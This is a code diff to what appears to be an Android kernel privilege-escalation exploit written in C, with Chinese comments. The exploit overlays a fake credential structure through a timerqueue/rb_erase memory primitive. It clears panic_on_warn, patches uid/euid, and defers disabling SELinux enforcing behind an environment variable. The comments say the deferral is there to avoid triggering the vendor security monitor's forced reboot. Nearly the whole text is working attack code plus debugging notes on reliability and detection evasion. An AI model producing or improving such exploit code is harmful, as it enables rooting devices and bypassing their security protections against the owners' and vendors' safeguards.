@@ -1010,6 +1010,22 @@ static int probe_slide(unsigned char *raw, unsigned long long *out_slide)
     return 0;
 }
 
+/* 读当前 SELinux 是否 enforcing；读不到返回 -1（不当作 0）。 */
+static int selinux_enforcing(void)
+{
+    FILE *f = fopen("/sys/fs/selinux/enforce", "r");
+    int v = -1;
+
+    if (f)
+    {
+        if (fscanf(f, "%d", &v) != 1)
+            v = -1;
+        fclose(f);
+    }
+    logf("[ksu] selinux enforce=%d\n", v);
+    return v;
+}
+
 static int read_panic_on_warn(void)
 {
     FILE *f = fopen("/proc/sys/kernel/panic_on_warn", "r");
@@ -2215,22 +2231,15 @@ int main(int argc, char **argv)
         /*
          * 顺序是关键，不能调换：
          *
-         *   ① selinux 清零  —— 关掉 enforcing，后面才能在 shell 域读 sysctl
-         *   ② panic_on_warn —— 必须**早于** fake cred。
+         *   ① panic_on_warn —— 必须**早于** fake cred。
          *      fake cred 的 payload 把 parent 写成 node 自身（pc == node），
          *      这是唯一能让 timerqueue 清理循环自然结束的形状，代价是
          *      timerqueue_del 开头的 WARN_ON_ONCE(RB_EMPTY_NODE) 一定会触发。
-         *      panic_on_warn=1 时那一下当场 panic —— 实测就是日志停在
-         *      "cred writes landed, waking child" 之后重启。
-         *   ③ fake cred —— 叠在 node 上，把 task->cred 指过去
-         *   ④ uid/euid 修补 —— rb_erase 会用 target 弄脏 uid/gid
-         *
-         * 原来的顺序是 fake_cred 最先，等于在 panic_on_warn 还开着的时候就
-         * 去踩那个 WARN，必然重启。
+         *      panic_on_warn=1 时那一下当场 panic。
+         *   ② fake cred —— 叠在 node 上，把 task->cred 指过去
+         *   ③ uid/euid 修补 —— rb_erase 会用 target 弄脏 uid/gid
+         *   ④ selinux 清零 —— **必须最后**，见下面的说明
          */
-        if (stage_write(SELINUX_STATE_STATIC + g_slide - 7, 0,
-                        "selinux", raw, NULL))
-            park_forever("selinux write failed");
         /*
          * 读不到（shell 域没有 /proc/sys/kernel/panic_on_warn 权限）时按
          * "可能是开的"处理，照样清零 —— 清零一个本来就是 0 的 sysctl 无害，
@@ -2254,6 +2263,39 @@ int main(int argc, char **argv)
         if (CRED_UID_OFF == 4 &&
             stage_write(fc.A + 0x14, 0, "fake_euid", raw, NULL))
             park_forever("fake euid fix failed");
+        /*
+         * SELinux 清零放最后，而且默认**不做**。
+         *
+         * 两个理由，都是实测/参考实现给的：
+         *
+         * 1. fake cred 的 security blob 四个 sid 已经写成 SECINITSID_KERNEL
+         *    （kernel 域），进程换 cred 之后本身就是 kernel 域，不依赖全局
+         *    permissive。关 enforcing 不是必需的。
+         *
+         * 2. HyperOS/ColorOS 的安全监控（safecenter）会把「enforcing 被改」
+         *    判定为破坏，十几秒内强制重启。放在最前面等于开局就把这个
+         *    计时器点着，后面几个 plant 还没做完系统就重启了 —— 这正是
+         *    日志停在 selinux 那一步就重启的原因。
+         *
+         * 所以只有在明确检测到仍处于 enforcing、且用户显式要求时才写。
+         * 环境变量 TIMER_FORCE_SELINUX=1 打开。
+         */
+        {
+            const char *force = getenv("TIMER_FORCE_SELINUX");
+            int enf = selinux_enforcing();
+
+            if (enf == 0)
+                logf("[+] selinux already permissive; skipping that plant\n");
+            else if (!force || strcmp(force, "1"))
+                logf("[!] keep enforcing=%d, rely on fake blob's kernel sid "
+                     "(set TIMER_FORCE_SELINUX=1 to override)\n", enf);
+            else if (stage_write(SELINUX_STATE_STATIC + g_slide - 7, 0,
+                                 "selinux", raw, NULL))
+                logf("[!] selinux write failed (rmmod may be blocked)\n");
+            else
+                logf("[+] selinux after write: enforce=%d\n",
+                     selinux_enforcing());
+        }
     }
     logf("[+] cred writes landed, waking child\n");
 
